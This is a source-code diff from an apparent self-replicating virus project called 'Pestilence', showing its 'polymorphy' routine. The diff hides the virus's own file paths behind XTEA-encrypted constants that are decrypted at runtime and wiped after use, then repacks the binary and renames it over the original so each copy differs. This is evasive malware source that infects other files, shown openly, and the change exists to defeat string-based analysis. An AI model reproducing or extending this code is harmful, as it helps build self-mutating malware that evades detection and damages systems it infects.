@@ -419,13 +419,18 @@ int infects_script(t_binary *binary, char *full_path)
 
 int polymorphy(void)
 {
-    char *pestilence = "./Pestilence";
-    char *tmp = "./.Pestilence2";
+    uint32_t file[4] = {0xe527ee17, 0x99959303, 0x3b66f1ac, 0xdae79039};
+    uint32_t temp[4] = {0xe527ee17, 0x99959303, 0x5417848c, 0xcea6f0f5};
 
     t_binary *binary = ft_calloc(1, sizeof(t_binary));
     if(!binary)
         return 1;
-    open_binary_in_memory(pestilence, binary);
+    char *bin = decrypt_xtea(sizeof(file) / sizeof(uint32_t), file);
+    if(!bin)
+        return 1;
+    open_binary_in_memory(bin, binary);
+    memset(bin, 0, strlen(bin));
+    free(bin);
     if(!binary->buffer)
         return 1;
 
@@ -490,13 +495,28 @@ int polymorphy(void)
         target_file_size = p.target_size;
         
     }
-    if(!write_output(target_file, target_file_size, tmp))
+    char *bin2 = decrypt_xtea(sizeof(temp) / sizeof(uint32_t), temp);
+    if(!bin2)
     {
         free_binary(binary);
         return free_packer(&p, 1);
     }
-    syscall(SYS_renameat, AT_FDCWD, tmp, AT_FDCWD, pestilence);
-
+    if(!write_output(target_file, target_file_size, bin2))
+    {
+        free_binary(binary);
+        return free_packer(&p, 1);
+    }
+    bin = decrypt_xtea(sizeof(file) / sizeof(uint32_t), file);
+    if(!bin)
+    {
+        free_binary(binary);
+        return free_packer(&p, 1);
+    }
+    syscall(SYS_renameat, AT_FDCWD, bin2, AT_FDCWD, bin);
+    memset(bin, 0, strlen(bin));
+    free(bin);
+    memset(bin2, 0, strlen(bin2));
+    free(bin2);
     free_binary(binary);
     return free_packer(&p, 0);
 }
